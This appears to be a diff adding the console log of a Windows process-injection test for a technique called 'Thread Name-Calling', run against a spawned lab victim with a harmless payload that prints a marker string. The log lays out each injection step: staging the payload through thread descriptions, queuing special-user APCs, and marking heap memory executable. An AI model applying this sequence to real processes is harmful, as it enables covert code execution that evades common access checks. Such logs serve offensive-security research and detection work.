@@ -1,0 +1,23 @@
+[*] Technique 9: Thread Name-Calling
+[+] payload: print_message (397 bytes)
+[*] required precondition: Windows 10 1607+ thread descriptions, special-user APC, and a non-suspended target thread returning to user mode
+[+] spawned victim pid=252 tid=3656 mode=sleep
+[*] lab victim precondition: --victim-mode sleep (loops in 50 ms Sleep slices for user-mode returns; test harness only)
+[+] target pid: 252 (spawned victim)
+[+] OpenProcess: success (no PROCESS_VM_WRITE, no PROCESS_CREATE_THREAD)
+[+] target thread: tid=3656 (spawned victim main thread)
+[+] remote PEB: 0x817bd8e000
+[+] scratch slot: PEB+0x340 = 0x000000817bd8e340 (initial 0x0)
+[+] NtSetInformationThread(ThreadNameInformation): staged 397 bytes (padded to 398, raw NUL-safe)
+[+] queued GetThreadDescription APC: tid=3656 routine=0x00007ff9128ce1f0 api=NtQueueApcThreadEx2(SPECIAL_USER_APC)
+[+] remote payload buffer: 0x000001ac897f9ff0 (397 bytes verified via GetThreadDescription)
+[+] VirtualProtectEx: heap page -> PAGE_EXECUTE_READWRITE (old protect=0x4)
+[+] queued execution APC: tid=3656 routine=0x000001ac897f9ff0 api=NtQueueApcThreadEx2(SPECIAL_USER_APC)
+[*] waiting 500 ms for special-user APC delivery
+[+] target process still running
+MutaGen-ICE
+[+] verified print_message output: MutaGen-ICE
+[+] VirtualProtectEx: restored heap page protection 0x4
+[+] cleared thread description
+[+] queued remote RtlFreeHeap: heap=0x000001ac897f0000 buffer=0x000001ac897f9ff0
+[*] cleanup: terminating spawned victim pid=252
